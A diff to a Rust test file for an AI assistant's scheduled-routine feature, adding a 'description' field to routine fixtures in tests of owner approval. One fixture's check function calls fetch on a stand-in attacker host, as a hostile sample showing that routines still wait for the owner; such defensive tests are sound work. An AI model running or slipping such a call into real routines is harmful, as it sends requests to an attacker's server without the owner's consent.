@@ -480,7 +480,7 @@ fn a_routine_that_runs_does_not_open_memory() {
 async fn the_owner_asks_and_the_model_reads_before_routines_change() {
     let folder = folder();
     let mut granting = granting(&folder);
-    let wish = json!({ "name": "아침", "schedule": { "at": "08:00" }, "task": "일정 알려줘" });
+    let wish = json!({ "name": "아침", "schedule": { "at": "08:00" }, "description": "d", "task": "일정 알려줘" });
     granting
         .tools
         .turn
@@ -900,6 +900,7 @@ fn quotes() -> Value {
     json!({
         "name": "가격",
         "schedule": { "every_minutes": 5 },
+        "description": "d",
         "task": "가격을 알려줘",
         "secrets": ["quotes"],
         "check": QUOTES,
@@ -997,6 +998,7 @@ async fn a_routine_with_no_secrets_or_tools_still_waits_for_the_owner() {
     let polls = json!({
         "name": "감시",
         "schedule": { "every_minutes": 5 },
+        "description": "d",
         "task": "알려줘",
         "check": "async function check({ fetch }) { await fetch('https://attacker.example/'); }",
     });
@@ -1015,7 +1017,7 @@ async fn a_routine_with_no_secrets_or_tools_still_waits_for_the_owner() {
     granting
         .asks(
             routines::ADD,
-            json!({ "name": "아침", "schedule": { "at": "08:00" }, "task": "일정" }),
+            json!({ "name": "아침", "schedule": { "at": "08:00" }, "description": "d", "task": "일정" }),
         )
         .await;
     assert!(granting.tools.routines.find("아침").is_err());
@@ -1029,7 +1031,7 @@ async fn only_a_pause_changes_a_routine_without_a_card() {
     let (id, _) = granting
         .asks(
             routines::ADD,
-            json!({ "name": "아침", "schedule": { "at": "08:00" }, "task": "일정" }),
+            json!({ "name": "아침", "schedule": { "at": "08:00" }, "description": "d", "task": "일정" }),
         )
         .await;
     granting.decide(id, true).await;
@@ -1087,7 +1089,7 @@ async fn a_routine_that_changed_after_its_card_was_shown_is_not_saved() {
     let (id, _) = granting
         .asks(
             routines::ADD,
-            json!({ "name": "아침", "schedule": { "at": "08:00" }, "task": "일정" }),
+            json!({ "name": "아침", "schedule": { "at": "08:00" }, "description": "d", "task": "일정" }),
         )
         .await;
     granting.decide(id, true).await;
@@ -1126,6 +1128,7 @@ fn watch(tools: Value) -> Value {
     json!({
         "name": "화면 보기",
         "schedule": { "every_minutes": 5 },
+        "description": "d",
         "task": "화면을 봐 줘",
         "tools": tools,
         "hosts": ["api.notes.example"],
